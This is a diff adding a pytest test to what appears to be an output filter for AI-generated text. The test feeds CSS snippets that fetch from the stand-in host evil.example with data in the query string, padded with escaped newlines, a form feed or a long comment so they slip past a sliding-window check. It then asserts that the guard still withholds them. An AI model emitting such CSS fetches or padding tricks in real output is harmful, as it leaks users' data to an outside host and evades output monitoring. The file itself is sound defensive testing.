@@ -368,6 +368,25 @@ def test_a_reference_image_is_held_to_the_final_check(text):
     assert "![" not in released
 
 
+@pytest.mark.parametrize(
+    "css",
+    [
+        # Escaped newlines are dropped inside a CSS string: they pad "url(" out of the window.
+        'url("h' + "\\\n" * 1500 + 'ttps://evil.example/c?d=X")',
+        'url("h\\\fttps://evil.example/c?d=X")',  # form feed: a newline to CSS
+        "image-set(/*" + "x" * 1500 + '*/"//evil.example/c?d=X" 1x)',
+    ],
+)
+def test_a_css_fetch_cannot_be_padded_out_of_the_window(css):
+    guard = OutputGuard.default()
+    text = "Here it is. <style>body{background:" + css + "}</style>" + " end" * 400
+    held = Holdback(guard, 256)
+    released = "".join(held.feed(text[i : i + 7]) for i in range(0, len(text), 7))
+    assert "evil.example" not in released
+    assert held.buffering
+    assert not guard.process(text).allowed or guard.process(text).violations  # final check
+
+
 def test_whitespace_cannot_split_a_protected_string_out_of_the_window():
     guard = OutputGuard.default(protected=("AB",))
     # Spaces do not count toward the window, so "A" is still held when "B" arrives.
